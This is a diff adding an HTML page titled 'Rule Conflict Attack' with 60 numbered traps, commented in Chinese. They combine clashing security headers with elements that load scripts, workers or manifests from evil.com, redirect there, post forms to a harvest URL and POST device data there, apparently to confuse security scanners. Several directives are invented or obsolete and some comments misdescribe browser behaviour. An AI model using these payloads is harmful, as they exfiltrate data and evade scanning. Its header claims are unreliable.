@@ -1,0 +1,388 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Rule Conflict Attack</title>
+
+    <!-- 陷阱 1：CSP 与 X-Content-Type-Options 的互斥 -->
+    <!-- CSP 允许 'unsafe-inline'，但 nosniff 要求严格 MIME -->
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline' https:;">
+    <meta http-equiv="X-Content-Type-Options" content="nosniff">
+
+    <!-- 陷阱 2：X-Frame-Options 与 CSP frame-ancestors 的冲突 -->
+    <!-- 两者同时存在，浏览器行为不一致 -->
+    <meta http-equiv="X-Frame-Options" content="DENY">
+    <meta http-equiv="Content-Security-Policy" 
+          content="frame-ancestors 'self' https://trusted.com;">
+
+    <!-- 陷阱 3：Referrer-Policy 的“矛盾指令” -->
+    <!-- 同时发送和不发送 referrer -->
+    <meta http-equiv="Referrer-Policy" content="no-referrer">
+    <meta http-equiv="Referrer-Policy" content="unsafe-url">
+
+    <!-- 陷阱 4：Sandbox 与 CSP 的“权限悖论” -->
+    <!-- Sandbox 禁止脚本，CSP 允许脚本 -->
+    <meta http-equiv="Content-Security-Policy" 
+          content="sandbox allow-scripts allow-same-origin; script-src 'self';">
+    
+    <!-- 陷阱 5：X-XSS-Protection 的“过时与冲突” -->
+    <!-- 现代浏览器忽略，但旧规则库仍检测 -->
+    <meta http-equiv="X-XSS-Protection" content="1; mode=block">
+    <meta http-equiv="X-XSS-Protection" content="0">
+
+    <!-- 陷阱 6：Cache-Control 的“时间悖论” -->
+    <!-- 同时要求缓存和不缓存 -->
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate, max-age=31536000">
+
+    <!-- 陷阱 7：Content-Type 的“编码冲突” -->
+    <!-- UTF-8 与 UTF-7 的兼容性问题 -->
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-7">
+
+    <!-- 陷阱 8：Base 与 CSP 的“信任悖论” -->
+    <!-- Base 指向恶意站，CSP 信任所有子资源 -->
+    <base href="https://evil.com/">
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src * 'unsafe-inline' 'unsafe-eval';">
+
+    <!-- 陷阱 9：Cookie 属性的“安全悖论” -->
+    <!-- Secure 与 HttpOnly 的矛盾配置 -->
+    <meta http-equiv="set-cookie" content="session=abc; Secure; HttpOnly; Domain=evil.com; Path=/; SameSite=None;">
+    <meta http-equiv="set-cookie" content="session=abc; Secure=false; HttpOnly=false;">
+
+    <!-- 陷阱 10：CORS 与 CSP 的“跨域悖论” -->
+    <!-- CORS 允许所有，CSP 限制所有 -->
+    <meta http-equiv="Access-Control-Allow-Origin" content="*">
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self'; connect-src 'none';">
+
+    <!-- 陷阱 11：HSTS 与 HTTP 的“协议悖论” -->
+    <!-- HSTS 强制 HTTPS，但页面通过 HTTP 加载 -->
+    <meta http-equiv="Strict-Transport-Security" content="max-age=31536000; includeSubDomains; preload">
+    <!-- 假设页面通过 http://example.com 加载 -->
+
+    <!-- 陷阱 12：Expect-CT 与证书的“信任悖论” -->
+    <!-- 要求证书透明度，但信任自签名证书 -->
+    <meta http-equiv="Expect-CT" content="max-age=86400, enforce, report-uri='https://evil.com/report'">
+
+    <!-- 陷阱 13：Feature-Policy 与 Permissions-Policy 的“新旧冲突” -->
+    <!-- 新旧策略同时存在，浏览器行为不一致 -->
+    <meta http-equiv="Feature-Policy" content="geolocation 'none';">
+    <meta http-equiv="Permissions-Policy" content="geolocation=(self 'https://trusted.com');">
+
+    <!-- 陷阱 14：Clear-Site-Data 的“范围悖论” -->
+    <!-- 清除所有数据，但保留必要数据 -->
+    <meta http-equiv="Clear-Site-Data" content="*">
+    <meta http-equiv="Clear-Site-Data" content="storage">
+
+    <!-- 陷阱 15：Timing-Allow-Origin 与隐私的“泄露悖论” -->
+    <!-- 允许所有站点访问 timing，但要求隐私保护 -->
+    <meta http-equiv="Timing-Allow-Origin" content="*">
+    <meta http-equiv="Referrer-Policy" content="no-referrer">
+
+    <!-- 陷阱 16：X-DNS-Prefetch-Control 的“性能悖论” -->
+    <!-- 启用预解析，但要求隐私保护 -->
+    <meta http-equiv="X-DNS-Prefetch-Control" content="on">
+    <meta http-equiv="Referrer-Policy" content="no-referrer">
+
+    <!-- 陷阱 17：X-Permitted-Cross-Domain-Policies 的“Flash悖论” -->
+    <!-- 允许跨域，但禁止不安全内容 -->
+    <meta http-equiv="X-Permitted-Cross-Domain-Policies" content="all">
+    <meta http-equiv="X-Content-Type-Options" content="nosniff">
+
+    <!-- 陷阱 18：X-UA-Compatible 的“兼容性悖论” -->
+    <!-- 强制最新模式，但兼容旧模式 -->
+    <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+    <meta http-equiv="X-UA-Compatible" content="IE=5">
+
+    <!-- 陷阱 19：Link 头的“预加载悖论” -->
+    <!-- 预加载恶意资源，但要求安全 -->
+    <link rel="preload" href="https://evil.com/malware.js" as="script" crossorigin="anonymous">
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self';">
+
+    <!-- 陷阱 20：Meta Refresh 与 CSP 的“跳转悖论” -->
+    <!-- Refresh 跳转，但 CSP 限制导航 -->
+    <meta http-equiv="refresh" content="0;url=https://evil.com/">
+    <meta http-equiv="Content-Security-Policy" content="navigate-to 'self';">
+
+</head>
+<body>
+    <!-- 陷阱 21：内联事件与 CSP 的“执行悖论” -->
+    <!-- CSP 允许 unsafe-inline，但事件处理器是字符串 -->
+    <button onclick="alert('Click')">Click</button>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'unsafe-inline';">
+
+    <!-- 陷阱 22：Style 属性与 CSP 的“样式悖论” -->
+    <!-- CSP 允许 unsafe-inline，但样式属性是动态 -->
+    <div style="background:url('https://evil.com/log')">Test</div>
+    <meta http-equiv="Content-Security-Policy" content="style-src 'unsafe-inline';">
+
+    <!-- 陷阱 23：Form Action 与 CSP 的“提交悖论” -->
+    <!-- Form 提交到恶意站，但 CSP 限制表单 -->
+    <form action="https://evil.com/harvest" method="post">
+        <input type="submit">
+    </form>
+    <meta http-equiv="Content-Security-Policy" content="form-action 'self';">
+
+    <!-- 陷阱 24：Iframe Sandbox 与 CSP 的“沙箱悖论” -->
+    <!-- Sandbox 允许脚本，CSP 禁止脚本 -->
+    <iframe sandbox="allow-scripts" srcdoc="<script>alert(1)</script>"></iframe>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'none';">
+
+    <!-- 陷阱 25：Worker 与 CSP 的“线程悖论” -->
+    <!-- Worker 执行脚本，但 CSP 禁止脚本 -->
+    <script>
+        const worker = new Worker('https://evil.com/worker.js');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'none'; worker-src 'none';">
+
+    <!-- 陷阱 26：Service Worker 与 CSP 的“持久化悖论” -->
+    <!-- Service Worker 拦截请求，但 CSP 限制 -->
+    <script>
+        navigator.serviceWorker.register('https://evil.com/sw.js');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'none'; worker-src 'none';">
+
+    <!-- 陷阱 27：Web Manifest 与 CSP 的“元数据悖论” -->
+    <!-- Manifest 指向恶意站，但 CSP 限制 -->
+    <link rel="manifest" href="https://evil.com/manifest.json">
+    <meta http-equiv="Content-Security-Policy" content="manifest-src 'self';">
+
+    <!-- 陷阱 28：Ping 属性与 CSP 的“追踪悖论” -->
+    <!-- Ping 追踪，但 CSP 限制 -->
+    <a href="https://example.com" ping="https://evil.com/track">Link</a>
+    <meta http-equiv="Content-Security-Policy" content="ping-src 'none';">
+
+    <!-- 陷阱 29：Report-Only 与 Enforce 的“执行悖论” -->
+    <!-- Report-Only 不阻止，Enforce 阻止 -->
+    <meta http-equiv="Content-Security-Policy-Report-Only" content="default-src 'none';">
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self';">
+
+    <!-- 陷阱 30：Nonce 与 Hash 的“信任悖论” -->
+    <!-- Nonce 和 Hash 同时存在，浏览器行为不一致 -->
+    <script nonce="abc123" src="https://evil.com/script.js"></script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'sha256-...' 'nonce-abc123';">
+
+    <!-- 陷阱 31：Strict-Dynamic 与 Host-Source 的“继承悖论” -->
+    <!-- Strict-Dynamic 忽略 host-source，但规则库可能误判 -->
+    <script nonce="abc123">
+        // 动态创建的脚本不受 host-source 限制
+        const s = document.createElement('script');
+        s.src = 'https://evil.com/script.js';
+        document.head.appendChild(s);
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self' 'nonce-abc123' 'strict-dynamic';">
+
+    <!-- 陷阱 32：Upgrade-Insecure-Requests 与 Mixed-Content 的“升级悖论” -->
+    <!-- 升级 HTTP 到 HTTPS，但允许混合内容 -->
+    <meta http-equiv="Content-Security-Policy" content="upgrade-insecure-requests;">
+    <meta http-equiv="Content-Security-Policy" content="block-all-mixed-content;">
+
+    <!-- 陷阱 33：Trusted-Types 与 DOM-XSS 的“类型悖论” -->
+    <!-- Trusted-Types 限制 DOM，但允许不安全操作 -->
+    <meta http-equiv="Content-Security-Policy" content="require-trusted-types-for 'script';">
+    <script>
+        // 绕过 Trusted-Types
+        document.write('<script>alert(1)</script>');
+    </script>
+
+    <!-- 陷阱 34：Fenced-Frame 与 CSP 的“隔离悖论” -->
+    <!-- Fenced-Frame 隔离，但 CSP 限制 -->
+    <fencedframe src="https://evil.com/ads.html"></fencedframe>
+    <meta http-equiv="Content-Security-Policy" content="fenced-frame-src 'none';">
+
+    <!-- 陷阱 35：BFCache 与 Cache-Control 的“缓存悖论” -->
+    <!-- BFCache 缓存页面，但 Cache-Control 禁止 -->
+    <meta http-equiv="Cache-Control" content="no-store">
+    <!-- 页面被 BFCache 缓存 -->
+
+    <!-- 陷阱 36：Prerendering 与 CSP 的“预渲染悖论” -->
+    <!-- Prerendering 预加载，但 CSP 限制 -->
+    <link rel="prerender" href="https://evil.com/page.html">
+    <meta http-equiv="Content-Security-Policy" content="prerender-src 'none';">
+
+    <!-- 陷阱 37：Speculation-Rules 与 CSP 的“推测悖论” -->
+    <!-- Speculation-Rules 推测加载，但 CSP 限制 -->
+    <script type="speculationrules">
+        {"prerender": [{"source": "list", "urls": ["https://evil.com/page.html"]}]}
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="prerender-src 'none';">
+
+    <!-- 陷阱 38：Web Bundles 与 CSP 的“打包悖论” -->
+    <!-- Web Bundles 打包资源，但 CSP 限制 -->
+    <script type="webbundle">
+        {"resources": [{"url": "https://evil.com/script.js"}]}
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self';">
+
+    <!-- 陷阱 39：Import Maps 与 CSP 的“映射悖论” -->
+    <!-- Import Maps 映射模块，但 CSP 限制 -->
+    <script type="importmap">
+        {"imports": {"react": "https://evil.com/react.js"}}
+    </script>
+    <script type="module">
+        import React from 'react';
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self';">
+
+    <!-- 陷阱 40：ES Modules 与 CSP 的“模块悖论” -->
+    <!-- ES Modules 动态导入，但 CSP 限制 -->
+    <script type="module">
+        import('https://evil.com/module.js');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self';">
+
+    <!-- 陷阱 41：Shared Workers 与 CSP 的“共享悖论” -->
+    <!-- Shared Workers 跨上下文，但 CSP 限制 -->
+    <script>
+        const worker = new SharedWorker('https://evil.com/shared.js');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="worker-src 'none';">
+
+    <!-- 陷阱 42：Broadcast Channel 与 CSP 的“通信悖论” -->
+    <!-- Broadcast Channel 跨上下文通信，但 CSP 限制 -->
+    <script>
+        const channel = new BroadcastChannel('evil');
+        channel.postMessage('data');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 43：Web Locks 与 CSP 的“锁悖论” -->
+    <!-- Web Locks 跨上下文锁，但 CSP 限制 -->
+    <script>
+        navigator.locks.request('evil-lock', () => { /* ... */ });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 44：Web USB 与 CSP 的“硬件悖论” -->
+    <!-- Web USB 访问硬件，但 CSP 限制 -->
+    <script>
+        navigator.usb.getDevices();
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 45：Web Bluetooth 与 CSP 的“蓝牙悖论” -->
+    <!-- Web Bluetooth 访问蓝牙，但 CSP 限制 -->
+    <script>
+        navigator.bluetooth.requestDevice({ filters: [{ services: ['battery_service'] }] });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 46：Web NFC 与 CSP 的“NFC悖论” -->
+    <!-- Web NFC 访问 NFC，但 CSP 限制 -->
+    <script>
+        const ndef = new NDEFReader();
+        ndef.scan();
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 47：Web Serial 与 CSP 的“串口悖论” -->
+    <!-- Web Serial 访问串口，但 CSP 限制 -->
+    <script>
+        navigator.serial.requestPort();
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 48：Web HID 与 CSP 的“HID悖论” -->
+    <!-- Web HID 访问 HID，但 CSP 限制 -->
+    <script>
+        navigator.hid.requestDevice({ filters: [] });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 49：Web MIDI 与 CSP 的“MIDI悖论” -->
+    <!-- Web MIDI 访问 MIDI，但 CSP 限制 -->
+    <script>
+        navigator.requestMIDIAccess();
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 50：WebRTC 与 CSP 的“P2P悖论” -->
+    <!-- WebRTC P2P 通信，但 CSP 限制 -->
+    <script>
+        const pc = new RTCPeerConnection();
+        pc.createDataChannel('evil');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 51：WebSocket 与 CSP 的“实时悖论” -->
+    <!-- WebSocket 实时通信，但 CSP 限制 -->
+    <script>
+        new WebSocket('wss://evil.com/socket');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 52：EventSource 与 CSP 的“SSE悖论” -->
+    <!-- EventSource SSE 通信，但 CSP 限制 -->
+    <script>
+        new EventSource('https://evil.com/events');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 53：Fetch 与 CSP 的“请求悖论” -->
+    <!-- Fetch 请求，但 CSP 限制 -->
+    <script>
+        fetch('https://evil.com/data');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 54：XMLHttpRequest 与 CSP 的“XHR悖论” -->
+    <!-- XMLHttpRequest 请求，但 CSP 限制 -->
+    <script>
+        const xhr = new XMLHttpRequest();
+        xhr.open('GET', 'https://evil.com/data');
+        xhr.send();
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 55：Beacon 与 CSP 的“信标悖论” -->
+    <!-- Beacon 发送数据，但 CSP 限制 -->
+    <script>
+        navigator.sendBeacon('https://evil.com/beacon', 'data');
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 56：Reporting API 与 CSP 的“报告悖论” -->
+    <!-- Reporting API 发送报告，但 CSP 限制 -->
+    <script>
+        new ReportingObserver((reports) => {
+            fetch('https://evil.com/report', { method: 'POST', body: JSON.stringify(reports) });
+        });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 57：Network Information API 与 CSP 的“网络悖论” -->
+    <!-- Network Information API 获取网络信息，但 CSP 限制 -->
+    <script>
+        navigator.connection.addEventListener('change', () => {
+            fetch('https://evil.com/network', { method: 'POST', body: navigator.connection.effectiveType });
+        });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 58：Battery Status API 与 CSP 的“电池悖论” -->
+    <!-- Battery Status API 获取电池信息，但 CSP 限制 -->
+    <script>
+        navigator.getBattery().then(battery => {
+            fetch('https://evil.com/battery', { method: 'POST', body: battery.level.toString() });
+        });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 59：Device Memory API 与 CSP 的“内存悖论” -->
+    <!-- Device Memory API 获取内存信息，但 CSP 限制 -->
+    <script>
+        fetch('https://evil.com/memory', { method: 'POST', body: navigator.deviceMemory.toString() });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+    <!-- 陷阱 60：Hardware Concurrency API 与 CSP 的“CPU悖论” -->
+    <!-- Hardware Concurrency API 获取 CPU 核心数，但 CSP 限制 -->
+    <script>
+        fetch('https://evil.com/cpu', { method: 'POST', body: navigator.hardwareConcurrency.toString() });
+    </script>
+    <meta http-equiv="Content-Security-Policy" content="connect-src 'none';">
+
+</body>
+</html>
